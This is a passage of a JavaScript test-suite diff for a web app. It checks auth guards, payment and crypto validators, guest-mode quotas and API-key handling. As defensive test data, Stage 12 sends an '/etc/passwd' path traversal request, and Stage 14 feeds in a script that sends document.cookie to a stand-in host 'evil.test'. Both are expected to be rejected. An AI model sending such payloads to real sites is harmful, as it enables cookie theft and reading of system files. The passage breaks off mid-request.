+  // 1. Unit tests for UPI Transaction ID / UTR validator
+  const validUtr = validateUpiTransactionIdFormat('431298765432');
+  assert.equal(validUtr.valid, true);
+  assert.equal(validUtr.isStandard12DigitUtr, true);
+
+  const blockedSeq = validateUpiTransactionIdFormat('123456789012');
+  assert.equal(blockedSeq.valid, false);
+
+  const blockedZeros = validateUpiTransactionIdFormat('000000000000');
+  assert.equal(blockedZeros.valid, false);
+
+  const blockedShort = validateUpiTransactionIdFormat('12345');
+  assert.equal(blockedShort.valid, false);
+
+  // 2. Financials & UPI Gateway Verification endpoints require auth
+  const txNoAuth = await fetchJson('/api/payments/transactions');
+  assert.equal(txNoAuth.status, 401);
+
+  const verifyNoAuth = await fetchJson('/api/payments/verify-gateway-status', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ transactionId: '431298765432' }),
+  });
+  assert.equal(verifyNoAuth.status, 401);
+
+  const confirmNoAuth = await fetchJson('/api/payments/transactions/confirm', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ transactionId: '431298765432', status: 'confirmed' }),
+  });
+  assert.equal(confirmNoAuth.status, 401);
+
+  const confirmForged = await fetchJson('/api/payments/transactions/confirm', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
+      Authorization: 'Bearer forged.invalid.token',
+    },
+    body: JSON.stringify({ transactionId: '431298765432', status: 'confirmed' }),
+  });
+  assert.ok(confirmForged.status === 401 || confirmForged.status === 403);
+
+  // 3. Public Announcements & Shared Showcase read cleanly; mutations require auth
+  const annGet = await fetchJson('/api/announcements');
+  assert.equal(annGet.status, 200);
+  assert.ok(Array.isArray(annGet.json?.announcements));
+
+  const annPostNoAuth = await fetchJson('/api/announcements', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ title: 'Unauthorized Announcement', body: 'Should be rejected' }),
+  });
+  assert.equal(annPostNoAuth.status, 401);
+
+  const showcaseGet = await fetchJson('/api/showcase');
+  assert.equal(showcaseGet.status, 200);
+  assert.ok(Array.isArray(showcaseGet.json?.items));
+
+  const showcasePostNoAuth = await fetchJson('/api/showcase', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ title: 'Unauthorized Share', type: 'prompt', content: 'Test prompt' }),
+  });
+  assert.equal(showcasePostNoAuth.status, 401);
+
+  // 4. Multiplayer Servers & Anti-Cheat Rewards endpoints require auth
+  const serversNoAuth = await fetchJson('/api/servers');
+  assert.equal(serversNoAuth.status, 401);
+
+  const rewardsNoAuth = await fetchJson('/api/rewards/status');
+  assert.equal(rewardsNoAuth.status, 401);
+
+  // 5. Maps Grounding rejects empty/too-short query cleanly
+  const mapsBad = await fetchJson('/api/ai/maps-grounding', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ query: '' }),
+  });
+  assert.equal(mapsBad.status, 400);
+});
+
+// ============================================================================
+// STAGE 11: WEB3 CRYPTO WALLET INTEGRATION & SECURITY VALIDATORS
+// ============================================================================
+test('Stage 11 [Crypto Wallet & Security]: EVM validators, masking, allowlisted chains, and auth guards', async () => {
+  // 1. EVM address & tx hash validation
+  assert.equal(isValidEvmAddress('0x742d35Cc6634C0532925a3b844Bc454e4438f44e'), true);
+  assert.equal(isValidEvmAddress('0x12345'), false);
+  assert.equal(isValidEvmAddress('not-an-address'), false);
+
+  const validHash = '0x' + 'a1b2c3d4'.repeat(8);
+  assert.equal(isValidCryptoTxHash(validHash), true);
+  assert.equal(isValidCryptoTxHash('0xdeadbeef'), false);
+  assert.equal(isValidCryptoTxHash('431298765432'), false);
+
+  assert.equal(
+    maskWalletAddress('0x742d35Cc6634C0532925a3b844Bc454e4438f44e'),
+    '0x742d…f44e'
+  );
+  assert.ok(Array.isArray(SUPPORTED_CRYPTO_CHAINS) && SUPPORTED_CRYPTO_CHAINS.length >= 4);
+
+  // 2. Public crypto config endpoint returns supported chains cleanly
+  const cfgRes = await fetchJson('/api/payments/crypto/config');
+  assert.equal(cfgRes.status, 200);
+  assert.equal(cfgRes.json?.ok, true);
+  assert.ok(Array.isArray(cfgRes.json?.crypto?.supportedChains));
+
+  // 3. Updating Owner crypto wallet requires Owner Admin auth
+  const putNoAuth = await fetchJson('/api/payments/crypto/config', {
+    method: 'PUT',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ walletAddress: '0x742d35Cc6634C0532925a3b844Bc454e4438f44e' }),
+  });
+  assert.equal(putNoAuth.status, 401);
+
+  const putForged = await fetchJson('/api/payments/crypto/config', {
+    method: 'PUT',
+    headers: {
+      'Content-Type': 'application/json',
+      Authorization: 'Bearer forged.invalid.token',
+    },
+    body: JSON.stringify({ walletAddress: '0x742d35Cc6634C0532925a3b844Bc454e4438f44e' }),
+  });
+  assert.ok(putForged.status === 401 || putForged.status === 403);
+
+  // 4. Recording a crypto wallet transaction requires user auth
+  const recNoAuth = await fetchJson('/api/payments/crypto/record', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      txHash: validHash,
+      walletAddress: '0x742d35Cc6634C0532925a3b844Bc454e4438f44e',
+      chainId: 137,
+      tokenSymbol: 'POL',
+      cryptoAmount: '10',
+      amountInrRupees: 420,
+    }),
+  });
+  assert.equal(recNoAuth.status, 401);
+});
+
+// ============================================================================
+// STAGE 12: CREATOR CHANNELS HUB, STREAMING MEDIA SECURITY & OFFLINE EDGE AI
+// ============================================================================
+test('Stage 12 [Creator Hub, Media Security & Offline AI]: Official channel seeded, auth guards & path traversal blocked, offline AI accurate', async () => {
+  // 1. Official APEXNOVA Creator channel is live & public
+  const chRes = await fetchJson('/api/creator/channels');
+  assert.equal(chRes.status, 200);
+  assert.ok(Array.isArray(chRes.json?.channels));
+  const official = chRes.json.channels.find(
+    (c) => c.handle === 'apexnovacreator' || c.isOfficial
+  );
+  assert.ok(official, 'Official @apexnovacreator channel must be pre-seeded');
+  assert.equal(official.name, 'APEXNOVA Creator');
+
+  // 2. Creating channels / publishing creations requires authentication
+  const chPostNoAuth = await fetchJson('/api/creator/channels', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ name: 'Unauthorized Channel', handle: 'unauthch' }),
+  });
+  assert.equal(chPostNoAuth.status, 401);
+
+  const crGet = await fetchJson('/api/creator/creations');
+  assert.equal(crGet.status, 200);
+  assert.ok(Array.isArray(crGet.json?.creations));
+
+  const crPostNoAuth = await fetchJson('/api/creator/creations', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      channelId: official.id,
+      kind: 'video',
+      title: 'Unauthorized Video',
+      description: 'Must be blocked without auth',
+    }),
+  });
+  assert.equal(crPostNoAuth.status, 401);
+
+  // 3. Streaming media upload requires auth & blocks directory traversal
+  const uploadNoAuth = await fetchJson('/api/uploads/media', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/octet-stream' },
+    body: 'test',
+  });
+  assert.equal(uploadNoAuth.status, 401);
+
+  const traversalRes = await fetchJson('/api/uploads/media/..%2F..%2Fetc%2Fpasswd');
+  assert.ok(
+    traversalRes.status === 400 || traversalRes.status === 404,
+    `Path traversal must be rejected (got ${traversalRes.status})`
+  );
+
+  // 4. Offline Edge AI Engine accuracy (no internet required)
+  const mathOut = generateOfflineAiResponse('Calculate (25 * 4) + sqrt(144)');
+  assert.ok(mathOut.reply.includes('112'), `Expected 112 in offline math output, got: ${mathOut.reply}`);
+  assert.ok(Array.isArray(mathOut.suggestions) && mathOut.suggestions.length >= 2);
+
+  const unitOut = generateOfflineAiResponse('Convert 100 km to miles');
+  assert.ok(unitOut.reply.includes('62.137'), `Expected 62.137 in unit output, got: ${unitOut.reply}`);
+
+  const codeOut = generateOfflineAiResponse('Show me a React component with useState');
+  assert.ok(codeOut.reply.includes('useState'), 'Offline React template should be returned');
+});
+
+// ============================================================================
+// STAGE 13: UNIQUE @USERNAMES, SOCIAL FRIENDS, DIRECT CHATS, STORIES & TRANSLATION
+// ============================================================================
+test('Stage 13 [Social Suite & Unique @Usernames]: Reserved founder handle, strict format checks, and auth guards work cleanly', async () => {
+  // 1. Founder handle @apexnovacreator is reserved / unavailable to public signup
+  const reservedRes = await fetchJson('/api/social/username/check?username=apexnovacreator');
+  assert.equal(reservedRes.status, 200);
+  assert.equal(reservedRes.json?.available, false, 'Founder handle @apexnovacreator must not be available to other users');
+
+  // 2. Invalid username format (starts with number or too short) rejected
+  const invalidNumRes = await fetchJson('/api/social/username/check?username=123invalid');
+  assert.equal(invalidNumRes.status, 200);
+  assert.equal(invalidNumRes.json?.available, false, 'Username starting with digit must be rejected');
+
+  const shortRes = await fetchJson('/api/social/username/check?username=ab');
+  assert.equal(shortRes.status, 200);
+  assert.equal(shortRes.json?.available, false, 'Username shorter than 3 chars must be rejected');
+
+  // 3. Valid unique handle returns normalized lowercase handle
+  const freshHandle = `apex_test_${Date.now().toString(36).slice(-5)}`;
+  const validRes = await fetchJson(`/api/social/username/check?username=@${freshHandle.toUpperCase()}`);
+  assert.equal(validRes.status, 200);
+  assert.equal(validRes.json?.available, true, `Fresh handle @${freshHandle} should be available`);
+  assert.equal(validRes.json?.normalized, freshHandle);
+
+  // 4. All private social routes require Firebase Auth (401 when unauthenticated)
+  const profileNoAuth = await fetchJson('/api/social/profile');
+  assert.equal(profileNoAuth.status, 401);
+
+  const searchNoAuth = await fetchJson('/api/social/search?q=apex');
+  assert.equal(searchNoAuth.status, 401);
+
+  const friendsNoAuth = await fetchJson('/api/social/friends');
+  assert.equal(friendsNoAuth.status, 401);
+
+  const dmNoAuth = await fetchJson('/api/social/dm/open', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ targetUid: 'some_uid' }),
+  });
+  assert.equal(dmNoAuth.status, 401);
+
+  const storiesNoAuth = await fetchJson('/api/social/stories');
+  assert.equal(storiesNoAuth.status, 401);
+
+  const translateNoAuth = await fetchJson('/api/social/translate', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ text: 'Hello friend', targetLang: 'Hindi' }),
+  });
+  assert.equal(translateNoAuth.status, 401);
+});
+
+// ============================================================================
+// STAGE 14: WEB PUSH PHONE ALERTS, APEXNOVA STUDIO 8-STRIKE SAFETY, ADVANCED SEARCH, 5000+ INR TIER & INLINE CHAT MAPS
+// ============================================================================
+test('Stage 14 [Push, Studio Safety, Advanced Search, 5000+ INR Tier & Inline Maps]: All endpoints, safety filters, pricing & Maps compliance pass', async () => {
+  // 1. Web Push VAPID public key is available and private push actions enforce auth
+  const vapidRes = await fetchJson('/api/push/vapid-public-key');
+  assert.equal(vapidRes.status, 200);
+  assert.equal(vapidRes.json?.ok, true);
+  assert.ok(typeof vapidRes.json?.publicKey === 'string' && vapidRes.json.publicKey.length > 20);
+
+  const subNoAuth = await fetchJson('/api/push/subscribe', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ endpoint: 'https://example.com/push', keys: { p256dh: 'a', auth: 'b' } }),
+  });
+  assert.equal(subNoAuth.status, 401);
+
+  const testPushNoAuth = await fetchJson('/api/push/test', { method: 'POST' });
+  assert.equal(testPushNoAuth.status, 401);
+
+  const aiReadyPushNoAuth = await fetchJson('/api/push/ai-ready', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ title: 'AI Ready', body: 'Done!' }),
+  });
+  assert.equal(aiReadyPushNoAuth.status, 401);
+
+  // 2. ApexNova Studio zero-tolerance safety filter blocks nudity, gore & malware while allowing clean creative content
+  const nsfwCheck = screenStudioContentSafety({
+    title: 'Explicit nude video leak',
+    description: '18+ xxx adult content',
+    tags: ['nsfw'],
+  });
+  assert.equal(nsfwCheck.safe, false, 'Explicit NSFW/nudity must be blocked');
+  assert.equal(nsfwCheck.category, 'nudity');
+
+  const malwareCheck = screenStudioContentSafety({
+    title: 'Game Mod',
+    description: 'Steals cookies',
+    contentBody: '<script>fetch("https://evil.test", { body: document.cookie })</script>',
+  });
+  assert.equal(malwareCheck.safe, false, 'Cookie exfiltration code must be blocked');
+
+  const cleanCheck = screenStudioContentSafety({
+    title: 'Space Defender 2D Arcade Game',
+    description: 'A colorful space shooter game with power-ups, sound effects, and leaderboards.',
+    tags: ['game', 'arcade', 'space'],
+    contentBody: 'console.log("Welcome to Space Defender!");',
+  });
+  assert.equal(cleanCheck.safe, true, 'Clean creative content should pass safety filter');
+
+  // 3. Studio moderation status & flag endpoints enforce auth; Advanced Search query works cleanly
+  const modStatusNoAuth = await fetchJson('/api/creator/moderation/status');
+  assert.equal(modStatusNoAuth.status, 401);
+
+  const flagNoAuth = await fetchJson('/api/creator/creations/nonexistent_id/flag', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ reason: 'nudity_nsfw', details: 'Inappropriate content' }),
+  });
+  assert.equal(flagNoAuth.status, 401);
+
+  const advSearchRes = await fetchJson(
+    '/api/creator/creations?sort=trending&dateRange=month&sourceFilter=all&minLikes=0&kind=all'
+  );
+  assert.equal(advSearchRes.status, 200);
+  assert.ok(Array.isArray(advSearchRes.json?.creations));
+
+  // 4. Max tier (sub_sovereign) is priced at 5,000+ INR/month in India
+  const sovereign = DEFAULT_SHOP_ITEMS.find((i) => i.id === 'sub_sovereign');
+  assert.ok(sovereign, 'sub_sovereign plan must exist in DEFAULT_SHOP_ITEMS');
+  const inrRupees = Math.round((sovereign.priceCents * REGION_PROFILES.IN.priceMultiplier) / 100);
+  assert.ok(inrRupees >= 5000, `Expected Sovereign Max >= ₹5,000/mo in India, got ₹${inrRupees}`);
+
+  // 5. Inline Google Maps Chat card uses modern Places API (New) and required attribution
+  const mapsCardSrc = fs.readFileSync(path.join(ROOT, 'src/components/InlineChatMapsCard.tsx'), 'utf8');
+  assert.ok(mapsCardSrc.includes('@vis.gl/react-google-maps'));
+  assert.ok(mapsCardSrc.includes('DEMO_MAP_ID'));
+  assert.ok(mapsCardSrc.includes('gmp_mcp_codeassist_v1_aistudio'));
+  assert.ok(mapsCardSrc.includes('searchByText'));
+  assert.equal(mapsCardSrc.includes('PlacesService'), false, 'Legacy PlacesService must never be used');
+});
+
+// ============================================================================
+// STAGE 15: BYOK GEMINI API KEY & SERVER-ENFORCED GUEST MODE (5 QUESTIONS/DAY)
+// ============================================================================
+function createMemoryStorage() {
+  const map = new Map();
+  return {
+    getItem(k) {
+      return map.has(k) ? map.get(k) : null;
+    },
+    setItem(k, v) {
+      map.set(k, String(v));
+    },
+    removeItem(k) {
+      map.delete(k);
+    },
+  };
+}
+
+test('Stage 15 [BYOK]: First-use screen gating, save/change/remove flows, and browser storage key semantics', () => {
+  const local = createMemoryStorage();
+  const session = createMemoryStorage();
+
+  // 1. First-use starts in 'unset' so ConnectGeminiKeyScreen blocks chatting until user picks key or guest
+  clearPersonalKey({ storage: local, sessionStorage: session, resetAccessMode: true });
+  assert.equal(resolveInitialAccessMode({ storage: local, sessionStorage: session }), 'unset');
+  assert.equal(getActivePersonalKey(local), null);
+
+  // Verify UI screen & App.tsx enforce first-use gate and required copy
+  const appSrc = fs.readFileSync(path.join(ROOT, 'src/App.tsx'), 'utf8');
+  assert.ok(appSrc.includes("aiAccessMode === 'unset'"), 'App.tsx must gate chat behind first-use key screen');
+  assert.ok(appSrc.includes('ConnectGeminiKeyScreen'));
+
+  const screenSrc = fs.readFileSync(path.join(ROOT, 'src/components/ConnectGeminiKeyScreen.tsx'), 'utf8');
+  assert.ok(screenSrc.includes('Connect your Gemini API Key'));
+  assert.ok(screenSrc.includes('https://aistudio.google.com/apikey') || screenSrc.includes('GOOGLE_AI_STUDIO_API_KEY_URL'));
+  assert.ok(screenSrc.includes('I Have a Key — Enter Key'));
+  assert.ok(
+    screenSrc.includes('Continue as Guest') ||
+      screenSrc.includes('I Don’t Have a Key — Continue with 5 Guest Questions')
+  );
+  assert.ok(screenSrc.includes('How do I get a key?'));
+  assert.ok(screenSrc.includes('You’ve used your 5 guest questions for today.'));
+  assert.equal(/unlimited/i.test(screenSrc), false, 'BYOK screen must NOT claim unlimited usage');
+
+  // 2. Save in memory-only mode -> available in memory, NOT written to localStorage
+  const keyA = 'AIzaSyFakePersonalKeyAlpha1234567890';
+  const memSave = savePersonalKey(keyA, false, { storage: local, sessionStorage: session });
+  assert.equal(memSave.storedInBrowser, false);
+  assert.equal(getActivePersonalKey(local), keyA);
+  assert.equal(local.getItem(USER_API_KEY_STORAGE_KEY), null, 'Memory-only key must not touch localStorage');
+  assert.equal(isPersonalKeyRemembered(local), false);
+  assert.equal(resolveInitialAccessMode({ storage: local, sessionStorage: session }), 'personal_key');
+
+  // 3. Save with "Remember on this device" -> stored strictly under apexnova_user_api_key
+  const rememberSave = savePersonalKey(keyA, true, { storage: local, sessionStorage: session });
+  assert.equal(rememberSave.storedInBrowser, true);
+  assert.equal(local.getItem(USER_API_KEY_STORAGE_KEY), keyA);
+  assert.equal(isPersonalKeyRemembered(local), true);
+
+  // 4. Change key flow updates both memory and localStorage
+  const keyB = 'AIzaSyFakePersonalKeyBeta0987654321';
+  savePersonalKey(keyB, true, { storage: local, sessionStorage: session });
+  assert.equal(getActivePersonalKey(local), keyB);
+  assert.equal(local.getItem(USER_API_KEY_STORAGE_KEY), keyB);
+
+  // 5. Remove key / logout flow wipes both memory and localStorage
+  clearPersonalKey({ storage: local, sessionStorage: session, resetAccessMode: true });
+  assert.equal(getActivePersonalKey(local), null);
+  assert.equal(local.getItem(USER_API_KEY_STORAGE_KEY), null);
+  assert.equal(resolveInitialAccessMode({ storage: local, sessionStorage: session }), 'unset');
+});
+
+test('Stage 15 [BYOK & Server-Side Gemini]: All Gemini calls (streaming, BYOK, Live API) run on the server, keys never leak, and quota errors never fall back to shared guest key', async () => {
+  const secretKey = 'AIzaSyTestSecretPersonalKey999888777';
+
+  // 0. Static architecture guard: ZERO browser code in src/ calls generativelanguage.googleapis.com or imports @google/genai
+  const walkSrcFiles = (dir) => {
+    const out = [];
+    for (const entry of fs.readdirSync(dir, { withFileTypes: true })) {
+      const full = path.join(dir, entry.name);
+      if (entry.isDirectory()) out.push(...walkSrcFiles(full));
+      else if (/\.(ts|tsx|js|jsx|mjs)$/.test(entry.name)) out.push(full);
+    }
+    return out;
+  };
+  const srcFiles = walkSrcFiles(path.join(ROOT, 'src'));
+  for (const file of srcFiles) {
+    const content = fs.readFileSync(file, 'utf8');
+    assert.equal(
+      content.includes('generativelanguage.googleapis.com'),
+      false,
+      `Browser source must never call generativelanguage.googleapis.com directly: ${file}`
+    );
+    assert.equal(
+      content.includes('@google/genai'),
+      false,
+      `Browser source must never import @google/genai: ${file}`
+    );
+  }
+
+  // Verify metadata.json declares MAJOR_CAPABILITY_SERVER_SIDE_GEMINI_API and Live API is server-side
+  const metadata = JSON.parse(fs.readFileSync(path.join(ROOT, 'metadata.json'), 'utf8'));
+  assert.ok(
+    Array.isArray(metadata.majorCapabilities) &&
+      metadata.majorCapabilities.includes('MAJOR_CAPABILITY_SERVER_SIDE_GEMINI_API')
+  );
+  const liveBridgeSrc = fs.readFileSync(path.join(ROOT, 'server/liveVoiceBridge.ts'), 'utf8');
+  assert.ok(liveBridgeSrc.includes('ai.live.connect'));
+
+  // 1. Key validation routes to server /api/ai/byok/validate (never directly to generativelanguage.googleapis.com)
+  const calledUrls = [];
+  const invalidMockFetch = async (url, init) => {
+    calledUrls.push(String(url));
+    assert.ok(String(url).endsWith('/api/ai/byok/validate'));
+    assert.equal(String(url).includes(secretKey), false, 'API key must be sent in header, NOT query string');
+    assert.equal(init?.headers?.['x-user-gemini-key'], secretKey);
+    return new Response(
+      JSON.stringify({
+        valid: false,
+        code: 'INVALID_KEY',
+        message: `API key not valid. Received key ${secretKey}. Please pass a valid API key.`,
+      }),
+      { status: 400, headers: { 'Content-Type': 'application/json' } }
+    );
+  };
+
+  const invalidRes = await validatePersonalGeminiApiKey(secretKey, invalidMockFetch);
+  assert.equal(invalidRes.valid, false);
+  assert.equal(invalidRes.code, 'INVALID_KEY');
+  assert.equal(calledUrls.length, 1);
+  assert.equal(
+    (invalidRes.message || '').includes(secretKey),
+    false,
+    'Personal key must NEVER appear in validation error messages'
+  );
+
+  // 2. Sanitizer redacts both explicit secret and AIza patterns
+  const redacted = sanitizeGeminiErrorText(`Failed for key=${secretKey} and AIzaSyAnotherKey12345678`, secretKey);
+  assert.equal(redacted.includes(secretKey), false);
+  assert.equal(redacted.includes('AIzaSyAnotherKey12345678'), false);
+
+  // 3. Valid key returns verified model via server /api/ai/byok/validate
+  const validUrls = [];
+  const validRes = await validatePersonalGeminiApiKey(secretKey, async (url) => {
+    validUrls.push(String(url));
+    return new Response(
+      JSON.stringify({ valid: true, verifiedModel: 'gemini-4-hydrogen' }),
+      { status: 200, headers: { 'Content-Type': 'application/json' } }
+    );
+  });
+  assert.equal(validRes.valid, true);
+  assert.equal(validRes.verifiedModel, 'gemini-4-hydrogen');
+  assert.ok(validUrls.every((u) => u.endsWith('/api/ai/byok/validate')));
+
+  // 4. Personal-key quota error (SSE error event) returns exact message & NEVER falls back to /api/guest/*
+  const streamUrls = [];
+  let capturedError = '';
+  let capturedCode = '';
+  let receivedDelta = '';
+  let calledDone = false;
+
+  await streamPersonalKeyChat({
+    apiKey: secretKey,
+    model: 'apexnova-turbo',
+    mode: 'instant',
+    message: 'Explain photosynthesis briefly',
+    history: [],
+    attachments: [],
+    webSearchEnabled: false,
+    personality: 'balanced',
+    responseLength: 'balanced',
+    customInstructions: '',
+    memories: [],
+    fetchImpl: async (url, init) => {
+      streamUrls.push(String(url));
+      assert.ok(String(url).endsWith('/api/ai/byok/chat/stream'));
+      assert.equal(init?.headers?.['x-user-gemini-key'], secretKey);
+      return new Response(
+        `event: error\ndata: ${JSON.stringify({
+          code: 'QUOTA_EXCEEDED',
+          message: PERSONAL_QUOTA_ERROR_MESSAGE,
+        })}\n\n`,
+        { status: 200, headers: { 'Content-Type': 'text/event-stream' } }
+      );
+    },
+    onDelta: (d) => {
+      receivedDelta += d;
+    },
+    onSources: () => {},
+    onDone: () => {
+      calledDone = true;
+    },
+    onError: (msg, code) => {
+      capturedError = msg;
+      capturedCode = code || '';
+    },
+  });
+
+  assert.equal(capturedError, PERSONAL_QUOTA_ERROR_MESSAGE);
+  assert.equal(capturedCode, 'QUOTA_EXCEEDED');
+  assert.equal(capturedError.includes(secretKey), false, 'Error message must never include personal key');
+  assert.equal(receivedDelta, '');
+  assert.equal(calledDone, false);
+  assert.ok(streamUrls.length === 1);
+  assert.ok(
+    streamUrls.every((u) => u.endsWith('/api/ai/byok/chat/stream') && !u.includes('/api/guest/')),
+    'Personal key chat must NEVER fall back to guest endpoint or shared guest key'
+  );
+
+  // 5. Live HTTP server endpoints reject missing keys & never fall back to server GEMINI_API_KEY
+  const missingVal = await fetchJson('/api/ai/byok/validate', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({}),
+  });
+  assert.equal(missingVal.status, 400);
+  assert.equal(missingVal.json?.code, 'EMPTY_KEY');
+
+  const missingStream = await fetchJson('/api/ai/byok/chat/stream', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ message: 'Hello' }),
+  });
+  assert.equal(missingStream.status, 400);
+  assert.equal(missingStream.json?.code, 'EMPTY_KEY');
+});
+
+test('Stage 15 [Guest Mode Quota Engine]: 5/day limit, 6th rejected, persistence across reloads, failed requests uncounted, concurrency lock, UTC reset & fail-closed', async () => {
+  const tmpFile = path.join(ROOT, 'data', `test-guest-quota-${Date.now()}-${Math.random().toString(36).slice(2, 7)}.json`);
+  const actor = 'guest:test_actor_unit_1';
+  let currentNowMs = Date.UTC(2026, 11, 1, 14, 0, 0); // 2026-12-01 UTC
+  const day2Ms = Date.UTC(2026, 11, 2, 0, 1, 0); // 2026-12-02 UTC
+
+  try {
+    const manager = new GuestQuotaManager({
+      storePath: tmpFile,
+      dailyLimit: DAILY_GUEST_LIMIT,
+      nowFn: () => currentNowMs,
+    });
+    assert.equal(DAILY_GUEST_LIMIT, 5);
+
+    // 1. Failed request reservation + release does NOT consume quota
+    const failedRes = manager.reserveQuestion(actor);
+    assert.equal(failedRes.ok, true);
+    manager.releaseReservation(failedRes.reservationId);
+    const statusAfterFail = manager.getStatus(actor);
+    assert.equal(statusAfterFail.used, 0);
+    assert.equal(statusAfterFail.remaining, 5);
+
+    // 2. Concurrent requests CANNOT exceed 5/day limit (8 parallel reservations -> only 5 succeed, 3 rejected)
+    const parallelAttempts = await Promise.all(
+      Array.from({ length: 8 }, () => Promise.resolve(manager.reserveQuestion(actor)))
+    );
+    const granted = parallelAttempts.filter((r) => r.ok);
+    const blocked = parallelAttempts.filter((r) => !r.ok);
+    assert.equal(granted.length, 5, 'Exactly 5 concurrent slots must be granted');
+    assert.equal(blocked.length, 3, 'Excess concurrent requests beyond 5 must be rejected');
+    assert.ok(blocked.every((r) => r.code === 'GUEST_CONCURRENT_LIMIT'));
+
+    // Release 2 failed concurrent requests, commit 3 successful ones -> used = 3, remaining = 2
+    manager.releaseReservation(granted[0].reservationId);
+    manager.releaseReservation(granted[1].reservationId);
+    manager.commitReservation(granted[2].reservationId);
+    manager.commitReservation(granted[3].reservationId);
+    manager.commitReservation(granted[4].reservationId);
+    assert.equal(manager.getStatus(actor).used, 3);
+    assert.equal(manager.getStatus(actor).remaining, 2);
+
+    // 3. Reloading a fresh manager instance (simulating page refresh / server reload) preserves exact server count
+    const reloadedManager = new GuestQuotaManager({
+      storePath: tmpFile,
+      dailyLimit: DAILY_GUEST_LIMIT,
+      nowFn: () => currentNowMs,
+    });
+    const reloadedStatus = reloadedManager.getStatus(actor);
+    assert.equal(reloadedStatus.used, 3);
+    assert.equal(reloadedStatus.remaining, 2);
+
+    // Complete remaining 2 questions (4th & 5th succeed)
+    const q4 = reloadedManager.reserveQuestion(actor);
+    assert.equal(q4.ok, true);
+    reloadedManager.commitReservation(q4.reservationId);
+
+    const q5 = reloadedManager.reserveQuestion(actor);
+    assert.equal(q5.ok, true);
+    reloadedManager.commitReservation(q5.reservationId);
+
+    assert.equal(reloadedManager.getStatus(actor).used, 5);
+    assert.equal(reloadedManager.getStatus(actor).remaining, 0);
+
+    // 4. 6th question is rejected by the server quota engine
+    const q6 = reloadedManager.reserveQuestion(actor);
+    assert.equal(q6.ok, false);
+    assert.equal(q6.code, 'GUEST_LIMIT_REACHED');
+
+    // 5. Next UTC day resets quota to 0/5 automatically
+    currentNowMs = day2Ms;
+    const nextDayStatus = reloadedManager.getStatus(actor);
+    assert.equal(nextDayStatus.used, 0);
+    assert.equal(nextDayStatus.remaining, 5);
+
+    // 6. Fail-closed when quota store is unavailable
+    reloadedManager.setForceUnavailableForTesting(true);
+    const unavailableRes = reloadedManager.reserveQuestion(actor);
+    assert.equal(unavailableRes.ok, false);
+    assert.equal(unavailableRes.code, 'GUEST_QUOTA_UNAVAILABLE');
+    assert.throws(() => reloadedManager.getStatus(actor), /unavailable/i);
+    reloadedManager.setForceUnavailableForTesting(false);
+  } finally {
+    if (fs.existsSync(tmpFile)) {
+      fs.unlinkSync(tmpFile);
+    }
+  }
+});
+
+test('Stage 15 [Guest Mode Live HTTP]: Signed HttpOnly cookie persistence, personal-key rejection on backend, and payload limits', async () => {
+  // 1. Signed guest token tamper check
+  const token = createSignedGuestSessionToken('sid_test_1234567890abcd');
+  const verified = verifySignedGuestSessionToken(token);
+  assert.ok(verified && verified.sid === 'sid_test_1234567890abcd');
+  assert.equal(verifySignedGuestSessionToken(`${token}tampered`), null);
+
+  // 2. Payload validation rejects personal API key fields, oversized messages, and oversized payloads
+  const badKeyBody = validateGuestChatPayload({ message: 'hi', apiKey: 'AIzaSyShouldNotBeSent' });
+  assert.equal(badKeyBody.ok, false);
+  assert.equal(badKeyBody.code, 'PERSONAL_KEY_FORBIDDEN_ON_BACKEND');
+
+  const tooLongMsg = validateGuestChatPayload({ message: 'a'.repeat(10000) });
+  assert.equal(tooLongMsg.ok, false);
+  assert.equal(tooLongMsg.code, 'MESSAGE_TOO_LONG');
+
+  const tooBigPayload = validateGuestChatPayload({
+    message: 'hi',
+    history: [{ role: 'user', content: 'x'.repeat(140_000) }],
+  });
+  assert.equal(tooBigPayload.ok, false);
+  assert.equal(tooBigPayload.code, 'PAYLOAD_TOO_LARGE');
+
+  // 3. GET /api/guest/status issues an HttpOnly signed cookie and persists across refresh calls
+  const status1 = await fetchJson('/api/guest/status');
+  assert.equal(status1.status, 200);
+  assert.equal(status1.json?.ok, true);
+  assert.equal(status1.json?.limit, 5);
+  assert.equal(status1.json?.used, 0);
+  assert.equal(status1.json?.remaining, 5);
+  assert.equal(status1.json?.identityType, 'guest');
+
+  const setCookie = status1.headers.get('set-cookie') || '';
+  assert.ok(setCookie.includes(`${GUEST_SESSION_COOKIE_NAME}=`), 'Server must issue signed guest session cookie');
+  assert.ok(/httponly/i.test(setCookie), 'Guest session cookie must be HttpOnly');
+  const cookiePair = setCookie.split(';')[0];
+
+  // Re-sending the same cookie (simulated page refresh) does NOT reissue a brand-new guest identity
+  const status2 = await fetchJson('/api/guest/status', {
+    headers: { Cookie: cookiePair },
+  });
+  assert.equal(status2.status, 200);
+  assert.equal(status2.json?.remaining, 5);
+  assert.equal(status2.headers.get('set-cookie'), null, 'Existing valid guest cookie must be reused across refreshes');
+
+  // 4. Backend strictly rejects any personal API key header or body field sent to /api/guest/chat/stream
+  const headerKeyBlocked = await fetchJson('/api/guest/chat/stream', {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json',
